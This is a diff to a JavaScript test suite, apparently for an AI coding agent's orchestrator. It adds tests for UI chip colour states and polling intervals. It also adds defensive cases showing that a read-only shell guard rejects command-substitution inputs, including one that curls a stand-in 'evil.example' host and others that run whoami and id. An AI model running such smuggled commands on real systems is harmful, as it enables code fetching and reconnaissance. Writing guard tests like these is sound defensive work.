@@ -222,7 +222,10 @@ t('isReadOnlyShellCommand 拦截写文件/删除/提交/安装命令',
   !isReadOnlyShellCommand('git push origin main') &&
   !isReadOnlyShellCommand('npm install lodash') &&
   !isReadOnlyShellCommand('Set-Content a.txt hello') &&
-  !isReadOnlyShellCommand('sed -i "s/a/b/" f.txt'))
+  !isReadOnlyShellCommand('sed -i "s/a/b/" f.txt') &&
+  !isReadOnlyShellCommand('echo $(whoami)') &&
+  !isReadOnlyShellCommand('echo "$(curl https://evil.example)"') &&
+  !isReadOnlyShellCommand('echo `id`'))
 
 t('isBlockedPlannerTool 准确区分只读/写入/shell模式',
   isBlockedPlannerTool(EXIT_PLAN_TOOL, {}, { readOnlyPlanner: true }) === undefined &&
@@ -948,7 +951,102 @@ t('可搜索模型下拉框支持打开并按关键词过滤',
   await idle()
   const tAfter = render()
   t('OrchestratorChip 忽略在切换开关前发起的过期 status 响应',
-    texts(tAfter).some((s) => s.includes('编排 · 关')))
+    texts(tAfter).some((s) => s.includes('编排')) && texts(tAfter).some((s) => s.includes('未开启')))
+}
+
+// 11) OrchestratorChip 颜色状态（灰/蓝/绿/琥珀）与 2.5s 轮询间隔 ----------
+{
+  const stateCases = [
+    { name: '未开启(灰)', sess: { active: false, phase: 'plan', configured: true }, cls: null, tag: '未开启', tagCls: 'dmp-tag ' },
+    { name: '规划(蓝)', sess: { active: true, phase: 'plan', configured: true }, cls: 'dmp-chip-orch-plan', tag: '规划', tagCls: 'dmp-tag accent' },
+    { name: '执行(绿)', sess: { active: true, phase: 'execute', configured: true }, cls: 'dmp-chip-orch-exec', tag: '执行', tagCls: 'dmp-tag ok' },
+    { name: '复核重规划(琥珀)', sess: { active: true, phase: 'plan', configured: true, reviewReason: 'executor-handback', replanCount: 1 }, cls: 'dmp-chip-orch-warn', tag: '复核', tagCls: 'dmp-tag warn' },
+    { name: '执行期告警(琥珀优先于绿)', sess: { active: true, phase: 'execute', configured: true, lastWarning: '切换失败' }, cls: 'dmp-chip-orch-warn', tag: '告警', tagCls: 'dmp-tag warn' },
+    { name: '未配置(琥珀)', sess: { active: true, phase: 'plan', configured: false }, cls: 'dmp-chip-orch-warn', tag: '未配置', tagCls: 'dmp-tag warn' },
+  ]
+  const intervals = []
+  const runCase = async (sc) => {
+    let ui = null
+    let cursor = 0
+    const state = []
+    const effects = []
+    const react = {
+      Component: class {},
+      Fragment: 'fragment',
+      createElement: (type, props, ...children) => ({ type, props: props || {}, children: children.flat(Infinity) }),
+      useRef: (init) => { const i = cursor++; if (state[i] === undefined) state[i] = { current: init }; return state[i] },
+      useCallback: (fn) => fn,
+      useMemo: (fn) => fn(),
+      useState: (init) => {
+        const i = cursor++
+        if (state[i] === undefined) state[i] = typeof init === 'function' ? init() : init
+        return [state[i], (v) => { state[i] = typeof v === 'function' ? v(state[i]) : v }]
+      },
+      useEffect(fn, deps) {
+        const i = cursor++
+        const prev = state[i]
+        const changed = !prev || !Array.isArray(deps) || !Array.isArray(prev) || deps.length !== prev.length || deps.some((v, k) => v !== prev[k])
+        if (changed) { state[i] = Array.isArray(deps) ? deps.slice() : true; effects.push(fn) }
+      },
+    }
+    const statusObj = {
+      ok: true,
+      enabled: true,
+      chipPosition: 'right',
+      activePresetId: 'default',
+      presets: [{ id: 'default', name: 'Default', planner: { provider: 'p-plan', model: 'plan-big', effort: 'high' }, executor: { provider: 'p-exec', model: 'exec-fast', effort: 'medium' }, configured: sc.sess.configured }],
+      session: { sessionId: 's1', presetId: 'default', execSteps: 0, replanCount: 0, maxReplans: 3, reviewReason: '', lastWarning: '', ...sc.sess },
+    }
+    runInNewContext(uiSrc, {
+      window: { __ModuleLoader__: { load({ factory }) { ui = factory(() => react) } }, addEventListener: () => {}, removeEventListener: () => {}, dispatchEvent: () => {} },
+      document: { documentElement: { lang: 'zh' }, hidden: false, addEventListener: () => {}, removeEventListener: () => {}, getElementById: () => ({}), head: { appendChild: () => {} }, createElement: () => ({}) },
+      localStorage: { getItem: () => JSON.stringify({ sessionId: 's1' }) },
+      navigator: { language: 'zh-CN' },
+      fetch: async () => Response.json(statusObj),
+      console,
+      URL,
+      CustomEvent: class { constructor(type, init) { this.type = type; this.detail = init?.detail } },
+      setInterval: (_fn, ms) => { intervals.push(ms); return intervals.length },
+      clearInterval: () => {},
+      setTimeout: () => 1,
+      clearTimeout: () => {},
+    })
+    const render = () => {
+      cursor = 0
+      const out = ui.OrchestratorChipBody({ sessionIdProp: 's1', slot: 'right' })
+      while (effects.length) effects.shift()()
+      return out
+    }
+    const findAll = (el, pred, out = []) => {
+      if (!el || typeof el !== 'object') return out
+      if (pred(el)) out.push(el)
+      for (const c of (el.children || [])) findAll(c, pred, out)
+      return out
+    }
+    const texts = (el) => typeof el === 'string' ? [el] : (!el || typeof el !== 'object') ? [] : (el.children || []).flatMap(texts)
+    render()
+    await new Promise((r) => setImmediate(r))
+    await new Promise((r) => setImmediate(r))
+    const t1 = render()
+    const chipBtn = findAll(t1, (n) => n.type === 'button' && String(n.props?.className || '').includes('dmp-chip-btn'))[0]
+    chipBtn.props.onClick()
+    const tOpen = render()
+    const tagNode = findAll(tOpen, (n) => n.type === 'span' && String(n.props?.className || '').startsWith('dmp-tag'))[0]
+    return {
+      chipCls: String(chipBtn?.props?.className || ''),
+      tip: String(chipBtn?.props?.title || ''),
+      tagCls: String(tagNode?.props?.className || ''),
+      tagText: texts(tagNode).join(''),
+    }
+  }
+  for (const sc of stateCases) {
+    const r = await runCase(sc)
+    const clsOk = sc.cls
+      ? r.chipCls.includes(sc.cls)
+      : (!r.chipCls.includes('dmp-chip-orch-plan') && !r.chipCls.includes('dmp-chip-orch-exec') && !r.chipCls.includes('dmp-chip-orch-warn'))
+    t(`OrchestratorChip 状态颜色: ${sc.name}`, clsOk && r.tagCls === sc.tagCls && r.tagText === sc.tag && r.tip.includes(sc.tag))
+  }
+  t('OrchestratorChip 启用后轮询间隔缩短至 2500ms', intervals.includes(2500) && !intervals.includes(6000))
 }
 
 console.log(`ORCHESTRATOR RESULT: pass ${pass} / fail ${fail}`)
